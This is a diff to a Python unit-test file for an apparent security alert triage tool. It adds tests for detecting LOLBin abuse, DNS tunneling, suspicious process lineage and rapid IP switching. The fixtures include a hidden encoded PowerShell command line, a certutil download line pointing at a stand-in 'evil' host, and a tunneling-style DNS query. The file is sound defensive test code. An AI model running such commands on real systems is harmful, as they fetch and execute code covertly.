@@ -4,12 +4,15 @@ import os
 sys.path.insert(0, os.path.dirname(os.path.dirname(__file__)))
 
 import config
+import datetime as dt
+
 from sift.core.checks import (
-    _wilson_lower_bound, _ip_in_list,
+    _wilson_lower_bound, _ip_in_list, _shannon_entropy, _min_distinct_ip_gap_minutes,
     check_severity, check_critical_asset, check_bad_ip, check_bad_hash,
     check_off_hours, check_new_source_for_user, check_velocity,
     check_allowlisted_ip, check_allowlisted_user, check_allowlisted_hash,
     check_noisy_rule, check_duplicate_flood, check_threat_feed_ip, check_tor_exit,
+    check_lolbin, check_dns_tunneling, check_process_lineage,
 )
 
 
@@ -20,6 +23,7 @@ def _ctx(**kw):
         "ip_feed_hit": None, "hash_intel": None,
         "user_history": {"total": 0, "seen_this_ip": False},
         "recent_ips": set(),
+        "recent_ip_events": [],
     }
     base.update(kw)
     return base
@@ -167,6 +171,60 @@ class TestCheckVelocity(unittest.TestCase):
         ctx = _ctx(recent_ips={"1.1.1.1"})
         self.assertIsNone(check_velocity({"src_user": "bob", "src_ip": "1.1.1.1"}, ctx))
 
+    def test_rapid_ip_switch_adds_bonus(self):
+        now = dt.datetime.now()
+        recent = (now - dt.timedelta(minutes=1)).isoformat(timespec="seconds")
+        ctx = _ctx(
+            recent_ips={"1.1.1.1", "2.2.2.2"},
+            recent_ip_events=[("1.1.1.1", recent), ("2.2.2.2", recent)],
+        )
+        alert = {"src_user": "bob", "src_ip": "3.3.3.3"}
+        line = check_velocity(alert, ctx)
+        self.assertIsNotNone(line)
+        self.assertEqual(
+            line["points"],
+            config.WEIGHTS["velocity"] + config.WEIGHTS["velocity_rapid_switch_bonus"],
+        )
+
+    def test_slow_ip_switch_no_bonus(self):
+        now = dt.datetime.now()
+        t1 = (now - dt.timedelta(hours=2)).isoformat(timespec="seconds")
+        t2 = (now - dt.timedelta(hours=1)).isoformat(timespec="seconds")
+        ctx = _ctx(
+            recent_ips={"1.1.1.1", "2.2.2.2"},
+            recent_ip_events=[("1.1.1.1", t1), ("2.2.2.2", t2)],
+        )
+        alert = {"src_user": "bob", "src_ip": "3.3.3.3"}
+        line = check_velocity(alert, ctx)
+        self.assertIsNotNone(line)
+        self.assertEqual(line["points"], config.WEIGHTS["velocity"])
+
+    def test_no_events_no_bonus(self):
+        ctx = _ctx(recent_ips={"1.1.1.1", "2.2.2.2", "3.3.3.3"}, recent_ip_events=[])
+        alert = {"src_user": "bob", "src_ip": "4.4.4.4"}
+        line = check_velocity(alert, ctx)
+        self.assertEqual(line["points"], config.WEIGHTS["velocity"])
+
+
+class TestMinDistinctIpGapMinutes(unittest.TestCase):
+
+    def test_no_events_returns_none(self):
+        self.assertIsNone(_min_distinct_ip_gap_minutes([], "1.1.1.1"))
+
+    def test_same_ip_only_returns_none(self):
+        now = dt.datetime.now().isoformat(timespec="seconds")
+        self.assertIsNone(_min_distinct_ip_gap_minutes([("1.1.1.1", now)], "1.1.1.1"))
+
+    def test_computes_gap_between_different_ips(self):
+        t0 = (dt.datetime.now() - dt.timedelta(minutes=5)).isoformat(timespec="seconds")
+        gap = _min_distinct_ip_gap_minutes([("1.1.1.1", t0)], "2.2.2.2")
+        self.assertIsNotNone(gap)
+        self.assertAlmostEqual(gap, 5.0, delta=0.5)
+
+    def test_malformed_timestamp_skipped(self):
+        gap = _min_distinct_ip_gap_minutes([("1.1.1.1", "not-a-timestamp")], "2.2.2.2")
+        self.assertIsNone(gap)
+
 
 class TestAllowlists(unittest.TestCase):
 
@@ -241,6 +299,117 @@ class TestThreatFeedChecks(unittest.TestCase):
 
     def test_no_feed_hit(self):
         self.assertIsNone(check_threat_feed_ip({"src_ip": "1.2.3.4"}, _ctx()))
+
+
+class TestCheckLolbin(unittest.TestCase):
+
+    def test_lolbin_with_suspicious_arg_triggers(self):
+        alert = {"command_line": "powershell.exe -nop -w hidden -enc SQBFAFgA"}
+        line = check_lolbin(alert, _ctx())
+        self.assertIsNotNone(line)
+        self.assertEqual(line["points"], config.WEIGHTS["lolbin"])
+
+    def test_lolbin_without_suspicious_arg_no_signal(self):
+        # Ordinary, benign powershell.exe usage shouldn't trip the signal alone.
+        alert = {"command_line": "powershell.exe -File deploy.ps1"}
+        self.assertIsNone(check_lolbin(alert, _ctx()))
+
+    def test_suspicious_arg_without_lolbin_no_signal(self):
+        alert = {"command_line": "myapp.exe -enc something"}
+        self.assertIsNone(check_lolbin(alert, _ctx()))
+
+    def test_falls_back_to_rule_desc_when_no_command_line(self):
+        alert = {"rule_desc": "certutil.exe -urlcache -f downloadstring http://evil"}
+        line = check_lolbin(alert, _ctx())
+        self.assertIsNotNone(line)
+
+    def test_case_insensitive_match(self):
+        alert = {"command_line": "POWERSHELL.EXE -EncodedCommand SQBFAFgA"}
+        line = check_lolbin(alert, _ctx())
+        self.assertIsNotNone(line)
+
+    def test_no_command_line_or_rule_desc_no_signal(self):
+        self.assertIsNone(check_lolbin({}, _ctx()))
+
+
+class TestShannonEntropy(unittest.TestCase):
+
+    def test_empty_string_is_zero(self):
+        self.assertEqual(_shannon_entropy(""), 0.0)
+
+    def test_single_repeated_char_is_zero(self):
+        self.assertEqual(_shannon_entropy("aaaaaaaa"), 0.0)
+
+    def test_high_entropy_string_scores_higher_than_low_entropy(self):
+        low = _shannon_entropy("aaaabbbb")
+        high = _shannon_entropy("a1b2c3d4e5f6a7b8c9d0e1f2a3b4c5d6e7f8a9b0c1d2e3f4")
+        self.assertGreater(high, low)
+
+
+class TestCheckDnsTunneling(unittest.TestCase):
+
+    # 48-char hex-like label — a realistic encoded-payload chunk.
+    TUNNEL_QUERY = "a1b2c3d4e5f6a7b8c9d0e1f2a3b4c5d6e7f8a9b0c1d2e3f4.evil-tunnel.example.com"
+    # Ordinary long, hyphenated, multi-word hostname — must NOT trigger even
+    # though its raw character-level entropy is close to the tunneling case.
+    LEGIT_LONG_HOSTNAME = "static-assets-cdn-us-east-1-prod-cluster-nodes.mycompany.com"
+
+    def test_high_entropy_long_label_triggers(self):
+        line = check_dns_tunneling({"dns_query": self.TUNNEL_QUERY}, _ctx())
+        self.assertIsNotNone(line)
+        self.assertEqual(line["points"], config.WEIGHTS["dns_tunneling"])
+
+    def test_ordinary_hyphenated_hostname_does_not_trigger(self):
+        # Would false-positive on raw entropy alone (~3.6-3.9 bits/char) —
+        # the hyphen/underscore filter is what rules this out.
+        self.assertIsNone(check_dns_tunneling({"dns_query": self.LEGIT_LONG_HOSTNAME}, _ctx()))
+
+    def test_short_query_does_not_trigger(self):
+        self.assertIsNone(check_dns_tunneling({"dns_query": "mail.example.com"}, _ctx()))
+
+    def test_low_entropy_long_label_does_not_trigger(self):
+        query = "aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa.example.com"
+        self.assertIsNone(check_dns_tunneling({"dns_query": query}, _ctx()))
+
+    def test_no_dns_query_no_signal(self):
+        self.assertIsNone(check_dns_tunneling({}, _ctx()))
+        self.assertIsNone(check_dns_tunneling({"dns_query": None}, _ctx()))
+
+
+class TestCheckProcessLineage(unittest.TestCase):
+
+    def test_specific_suspicious_pair_triggers(self):
+        alert = {
+            "parent_process": "C:\\...\\WINWORD.EXE",
+            "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        }
+        line = check_process_lineage(alert, _ctx())
+        self.assertIsNotNone(line)
+        self.assertEqual(line["points"], config.WEIGHTS["process_lineage"])
+
+    def test_general_office_parent_lolbin_child_triggers(self):
+        # Not one of the specific SUSPICIOUS_LINEAGE pairs, but excel.exe is an
+        # office parent and rundll32.exe is a known LOLBin.
+        alert = {"parent_process": "excel.exe", "image": "rundll32.exe"}
+        line = check_process_lineage(alert, _ctx())
+        self.assertIsNotNone(line)
+
+    def test_ordinary_lineage_no_signal(self):
+        alert = {"parent_process": "explorer.exe", "image": "notepad.exe"}
+        self.assertIsNone(check_process_lineage(alert, _ctx()))
+
+    def test_office_parent_with_ordinary_child_no_signal(self):
+        alert = {"parent_process": "winword.exe", "image": "splwow64.exe"}
+        self.assertIsNone(check_process_lineage(alert, _ctx()))
+
+    def test_case_insensitive_match(self):
+        alert = {"parent_process": "WINWORD.EXE", "image": "POWERSHELL.EXE"}
+        self.assertIsNotNone(check_process_lineage(alert, _ctx()))
+
+    def test_missing_parent_or_child_no_signal(self):
+        self.assertIsNone(check_process_lineage({"image": "powershell.exe"}, _ctx()))
+        self.assertIsNone(check_process_lineage({"parent_process": "winword.exe"}, _ctx()))
+        self.assertIsNone(check_process_lineage({}, _ctx()))
 
 
 if __name__ == "__main__":
